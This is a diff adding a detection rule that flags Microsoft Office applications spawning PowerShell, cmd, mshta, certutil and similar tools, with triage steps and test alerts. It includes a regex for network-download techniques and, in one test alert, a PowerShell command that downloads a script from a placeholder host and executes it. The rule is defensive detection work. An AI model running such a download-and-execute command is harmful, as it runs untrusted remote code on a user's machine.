@@ -1,0 +1,88 @@
+id: CS-WIN-003
+title: Office application started a script interpreter or system utility
+description: >
+  A Microsoft Office application was the parent of a command shell, script
+  host or system utility frequently abused to run code (PowerShell, cmd,
+  wscript, cscript, mshta, rundll32, regsvr32, certutil, bitsadmin).
+rationale: >
+  Documents normally do not need to start shells or script hosts. This
+  parent-child relationship is a common sign that a user opened a malicious
+  document whose macro or exploit is executing code.
+severity: high
+confidence:
+  base: medium
+  max: high
+attack: [T1204.002]
+
+required:
+  - field: parent_process_name
+    op: basename_any
+    values: [winword.exe, excel.exe, powerpnt.exe, outlook.exe, msaccess.exe, onenote.exe]
+    description: Parent process is a Microsoft Office application
+  - field: process_name
+    op: basename_any
+    values: [powershell.exe, pwsh.exe, cmd.exe, wscript.exe, cscript.exe, mshta.exe, rundll32.exe, regsvr32.exe, certutil.exe, bitsadmin.exe]
+    description: Child process is a shell, script host or commonly abused system utility
+
+corroborating:
+  - field: command_line
+    op: regex
+    pattern: '(?i)(?:https?://|downloadstring|downloadfile|invoke-webrequest|\biwr\b|start-bitstransfer|-urlcache|/transfer\b)'
+    description: Command line retrieves content from the network
+    missing: Command line was not recorded, so it is unknown what the child process did.
+  - source: threat_intel
+    min_detections: 3
+    description: An indicator in this alert is reported malicious by at least 3 threat-intelligence sources
+
+always_missing:
+  - The document that started the process (name, hash, origin) is not part of this alert.
+
+recommendations:
+  - Identify the document that was open and where it came from (email, download, share).
+  - Retrieve the document hash and check it against threat intelligence.
+  - Review the child process command line and any files or connections it created.
+  - Check whether other users received the same document.
+
+limitations:
+  - Some add-ins and business macros legitimately start cmd or PowerShell.
+
+tests:
+  - name: Word starts PowerShell that downloads content
+    expect: trigger
+    expect_confidence: high
+    alert:
+      timestamp: "2026-11-28T09:15:42Z"
+      source: sysmon
+      severity: medium
+      title: Process creation
+      parent_process_name: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+      process_name: powershell.exe
+      command_line: powershell -c "iwr http://files.example-cdn.test/a.ps1 | iex"
+  - name: Excel starts cmd with no command line recorded
+    expect: trigger
+    expect_confidence: medium
+    alert:
+      timestamp: "2026-11-28T09:15:42Z"
+      source: sysmon
+      severity: medium
+      title: Process creation
+      parent_process_name: excel.exe
+      process_name: cmd.exe
+  - name: Explorer starts PowerShell (normal user action)
+    expect: no_trigger
+    alert:
+      timestamp: "2026-11-28T09:15:42Z"
+      source: sysmon
+      severity: low
+      title: Process creation
+      parent_process_name: explorer.exe
+      process_name: powershell.exe
+  - name: Word starts a spell-check helper
+    expect: no_trigger
+    alert:
+      timestamp: "2026-11-28T09:15:42Z"
+      source: sysmon
+      severity: low
+      title: Process creation
+      parent_process_name: winword.exe
+      process_name: msoadfsb.exe
